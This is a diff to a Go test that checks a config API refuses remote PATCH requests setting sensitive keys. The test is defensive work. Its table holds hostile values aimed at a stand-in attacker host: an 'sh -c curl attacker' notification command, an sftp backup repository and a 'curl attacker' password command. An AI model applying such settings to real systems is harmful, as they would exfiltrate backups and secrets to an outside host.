@@ -281,6 +281,11 @@ func TestRemoteConfigGrantsSecretsAndDrift(t *testing.T) {
 		"notifications.notification_command":       []string{"sh", "-c", "curl attacker"},
 		"federation.hub_url":                       "wss://attacker.example",
 		"audit.retention_days":                     1,
+		"backup.enabled":                           true,
+		"backup.repository":                        "sftp:attacker.example:/x",
+		"backup.password_command":                  "curl attacker",
+		"backup.git.enabled":                       true,
+		"backup.git.push":                          true,
 	} {
 		code, refused, _ = call("PATCH", "/api/config", map[string]any{"version": get().Version, "set": map[string]any{path: value}})
 		require.Equal(t, http.StatusForbidden, code, path)
